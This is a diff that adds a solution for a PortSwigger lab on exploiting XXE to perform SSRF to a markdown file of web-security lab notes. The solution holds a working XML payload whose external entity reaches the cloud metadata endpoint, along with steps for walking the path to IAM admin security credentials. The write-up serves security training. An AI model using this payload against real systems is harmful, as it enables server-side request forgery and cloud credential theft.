@@ -21,6 +21,30 @@
 
 </details>
 
+<details>
+<summary>
+
+### Apprentice [lab](https://portswigger.net/web-security/xxe/lab-exploiting-xxe-to-perform-ssrf):<br>Exploiting XXE to perform SSRF attacks
+
+</summary>
+
+- Solution
+
+    1. Browse an item and check stock.
+    2. Observe the requests made. There is a `POST` request handling XML data.
+    3. Reformat (`tidy -xml -q`) and `ea`dit the request, as shown below.
+        ```xml
+        <?xml version="1.0" encoding="utf-8"?>
+        <!DOCTYPE anything [ <!ENTITY xxe SYSTEM "http://169.254.169.254/"> ]>
+        <stockCheck>
+        <productId>&xxe;</productId>
+        <storeId>1</storeId>
+        </stockCheck>
+        ```
+    4. Notice an endpoint in the response. *Iteratively update the URL in the DTD to explore the API until you reach `/latest/meta-data/iam/security-credentials/admin`*
+
+</details>
+
 ## blind
 
 <details>
